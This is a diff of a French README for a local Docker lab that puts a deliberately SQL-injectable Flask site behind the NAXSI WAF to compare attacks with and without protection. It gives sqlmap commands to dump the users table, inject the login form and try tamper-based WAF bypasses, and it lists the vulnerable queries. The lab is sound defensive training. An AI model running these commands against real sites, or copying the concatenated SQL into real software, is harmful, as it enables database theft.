@@ -1,103 +1,90 @@
-# Lab NAXSI + nginx
+# Lab NAXSI + sqlmap
 
-Environnement de test pour **NAXSI**, le WAF (pare-feu applicatif) qui s'intègre
-à nginx sous forme de module. Le module n'existe pas dans l'image officielle
-nginx : le `Dockerfile` le compile depuis les sources, à la même version que
-l'image de base, puis le charge dynamiquement.
-
-## Architecture
+Lab de sécurité local : un **site volontairement vulnérable** aux injections SQL,
+une base **MariaDB**, et le WAF **NAXSI** (module nginx). Le même site est exposé
+de deux façons pour comparer :
 
 ```
-curl ──> waf (nginx + NAXSI, :8080) ──> backend (http-echo)
+                 ┌─ :5000  en direct ────────────┐
+sqlmap ──────────┤                               ├──► webapp (Flask) ──► db (MariaDB)
+                 └─ :8080  via NAXSI (nginx) ─────┘
 ```
 
-Le backend renvoie en JSON tout ce qu'il reçoit. Si une requête apparaît dans sa
-réponse, c'est qu'elle a traversé le WAF ; sinon NAXSI l'a arrêtée (403).
+- **:5000** — site nu : l'injection fonctionne, sqlmap réussit et dumpe la base.
+- **:8080** — même site derrière NAXSI : le WAF bloque les payloads de sqlmap.
+
+> ⚠️ `webapp/app.py` concatène l'entrée utilisateur dans ses requêtes SQL **exprès**.
+> Ce code n'a de sens que dans ce lab local.
 
 ## Démarrage
 
 ```bash
-docker compose up --build -d   # la compilation prend 1-3 min la 1re fois
-./test.sh                      # batterie de requêtes légitimes + attaques
+docker compose up --build -d     # db + webapp + waf (1re fois : compile NAXSI, ~2 min)
+./test.sh                        # montre injection OK en direct, bloquée via WAF
 ```
 
-## Vérifier les blocages
+## Tester avec sqlmap (`uv run`)
+
+Les dépendances (`sqlmap`, `requests`) sont dans `pyproject.toml`.
 
 ```bash
-# Requête légitime
-curl -i 'http://localhost:8080/?q=hello'
+# 1) En direct — sqlmap trouve l'injection
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch --dbms=mysql
 
-# SQLi -> 403
-curl -i 'http://localhost:8080/?id=1+UNION+SELECT+1,2,3--'
+# 2) Énumérer puis dumper la table des utilisateurs
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch --dbms=mysql --dbs
+uv run sqlmap -u "http://localhost:5000/product?id=1" --batch -D shop -T users --dump
 
-# Alertes détaillées (score, règle déclenchée, zone)
-docker compose logs waf | grep NAXSI_FMT
+# 3) Le formulaire de login (POST) est aussi injectable
+uv run sqlmap -u "http://localhost:5000/login" --data="user=alice&pass=x" --batch
+
+# 4) Via le WAF — sqlmap détecte NAXSI et n'y arrive plus
+uv run sqlmap -u "http://localhost:8080/product?id=1" --batch
+
+# 5) Tentative de contournement (NAXSI tient quand même par défaut)
+uv run sqlmap -u "http://localhost:8080/product?id=1" --batch \
+  --tamper=space2comment,charencode --random-agent --level=3 --risk=2
 ```
 
-Une ligne d'alerte ressemble à :
+Résultat observé : en direct sqlmap sort les 3 comptes (`alice`, `bob`, `admin`
+avec mots de passe en clair) ; via le WAF il affiche
+*« target is protected by some kind of WAF/IPS »* et toutes les 403.
 
+## Points injectables
+
+| Endpoint | Paramètre | Requête vulnérable |
+|---|---|---|
+| `GET /product?id=` | `id` | `... WHERE id = <id>` (numérique) |
+| `POST /login` | `user`, `pass` | `... WHERE username='<user>' AND password='<pass>'` |
+
+Données de départ : 4 produits, 3 utilisateurs (voir `db/init.sql`).
+
+## Voir ce que NAXSI bloque
+
+```bash
+docker compose logs waf | grep NAXSI_FMT | tail
 ```
-NAXSI_FMT: ip=172.18.0.1&server=localhost&uri=/login&config=block
-&rid=48cd5830...&cscore0=$SQL&score0=8&cscore1=$XSS&score1=8
-&zone0=BODY&id0=1007&var_name0=user&zone1=BODY&id1=1013&var_name1=user
-```
 
-- `id0`, `id1`… : identifiants des signatures déclenchées
-- `cscore0` / `score0` : catégorie et score cumulé
-- `zone0` / `var_name0` : où le motif a été trouvé (ici le champ POST `user`)
-- `config=block` : la requête a été bloquée (`learning` en mode apprentissage)
-
-Ces trois informations sont exactement ce qu'il faut pour écrire une whitelist.
+Chaque ligne donne la signature (`id0`), la catégorie et le score (`cscore0`/`score0`)
+et la zone touchée (`zone0`/`var_name0`) — de quoi écrire une whitelist dans
+`nginx/rules/custom.rules` (une `BasicRule` tient sur **une seule ligne**).
 
 ## Fichiers
 
 | Chemin | Rôle |
 |---|---|
+| `docker-compose.yml` | db + webapp + waf |
+| `webapp/app.py` | site Flask vulnérable (cible) |
+| `db/init.sql` | schéma + données de démonstration |
 | `nginx/Dockerfile` | compile `ngx_http_naxsi_module.so` |
-| `nginx/nginx.conf` | charge le module + inclut les règles (bloc `http`) |
-| `nginx/conf.d/default.conf` | active NAXSI et fixe les seuils (bloc `location`) |
-| `nginx/rules/custom.rules` | whitelists et règles maison |
-| `logs/` | `access.log` et `error.log` montés sur l'hôte |
+| `nginx/conf.d/default.conf` | active NAXSI et fixe les seuils |
+| `nginx/rules/custom.rules` | whitelists + règles maison |
+| `test.sh` | démonstration rapide |
+| `pyproject.toml` | dépendances `uv` (sqlmap) |
 
-## Régler les seuils
-
-Dans `nginx/conf.d/default.conf`, chaque `CheckRule` associe un score à une
-action. Baisser le seuil rend le WAF plus strict (et plus bavard en faux
-positifs) :
-
-```nginx
-CheckRule "$SQL >= 8" BLOCK;   # défaut
-CheckRule "$SQL >= 4" BLOCK;   # plus strict
-CheckRule "$SQL >= 8" LOG;     # journalise sans bloquer
-```
-
-## Mode apprentissage
-
-Avant de mettre en place un WAF sur une vraie application, on le passe en
-observation pour repérer les faux positifs :
-
-1. décommenter `LearningMode;` dans `nginx/conf.d/default.conf`
-2. `docker compose restart waf`
-3. utiliser l'application normalement
-4. lire les `NAXSI_FMT` dans `logs/error.log`
-5. écrire les whitelists correspondantes dans `nginx/rules/custom.rules` :
-   `BasicRule wl:1001 "mz:$URL:/search|$ARGS_VAR:id";`
-   (une `BasicRule` doit tenir sur **une seule ligne**)
-6. retirer `LearningMode` et redémarrer
-
-## Changer de version
+## Arrêt
 
 ```bash
-docker compose build --build-arg NGINX_VERSION=1.29.0 --build-arg NAXSI_VERSION=1.6
+docker compose down         # garde les données
+docker compose down -v      # supprime aussi le volume MariaDB
 ```
-
-La version nginx doit rester identique entre l'étape de compilation et l'image
-finale, sinon le chargement du module échoue (`module ... is not binary
-compatible`).
-
-## État vérifié
-
-`docker compose up --build -d && ./test.sh` → 3 requêtes légitimes en 200,
-9 attaques en 403 (SQLi en query et en body, XSS, traversal, RFI, et le XSS en
-header couvert par la règle maison `id:10001`).
-
